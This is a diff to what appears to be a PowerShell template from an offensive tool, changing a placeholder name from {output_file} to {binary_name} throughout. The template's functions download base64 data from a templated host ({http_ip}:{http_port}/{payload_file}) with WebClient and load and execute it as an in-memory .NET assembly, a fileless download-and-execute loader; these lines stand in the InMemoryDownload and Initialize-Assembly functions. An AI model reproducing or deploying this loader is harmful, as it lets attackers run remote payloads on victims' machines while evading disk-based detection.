@@ -1,4 +1,4 @@
-function Invoke-InMemoryAssembly-{output_file} {
+function Invoke-InMemoryAssembly-{binary_name} {
     [CmdletBinding()]
     param (
         [Parameter(Mandatory = $true)]
@@ -42,14 +42,14 @@ function Invoke-InMemoryAssembly-{output_file} {
     }
 }
 
-function Invoke-InMemoryDownload-{output_file} {
+function Invoke-InMemoryDownload-{binary_name} {
     [CmdletBinding()]
     param (
         [Parameter(Mandatory = $false)]
         [string]$Arguments = ""
     )
 
-    Write-Output "Starting in-memory download and execution of {output_file}"
+    Write-Output "Starting in-memory download and execution of {binary_name}"
     $script = @"
 `$data = (New-Object System.Net.WebClient).DownloadData('http://{http_ip}:{http_port}/{payload_file}');
 `$base64String = [System.Text.Encoding]::UTF8.GetString(`$data);
@@ -115,22 +115,22 @@ if (`$null -eq `$entryPoint) {
     }
 }
 
-function Invoke-InMemory-{output_file} {
+function Invoke-InMemory-{binary_name} {
     param (
         [Parameter(Mandatory = $false)]
         [string]$Arguments = ""
     )
     if ($Global:UseDownload) {
-        Write-Output "Using download method for {output_file}"
-        Invoke-InMemoryDownload-{output_file} -Arguments $Arguments
+        Write-Output "Using download method for {binary_name}"
+        Invoke-InMemoryDownload-{binary_name} -Arguments $Arguments
     }
     else {
-        Write-Output "Using in-memory assembly method for {output_file}"
-        Invoke-InMemoryAssembly-{output_file} -Assembly $Global:Assembly -Arguments $Arguments
+        Write-Output "Using in-memory assembly method for {binary_name}"
+        Invoke-InMemoryAssembly-{binary_name} -Assembly $Global:Assembly -Arguments $Arguments
     }
 }
 
-function Initialize-Assembly-{output_file} {
+function Initialize-Assembly-{binary_name} {
     $Global:UseDownload = $false
     $data = (New-Object System.Net.WebClient).DownloadData('http://{http_ip}:{http_port}/{payload_file}');
     $Global:Base64String = [System.Text.Encoding]::UTF8.GetString($data);
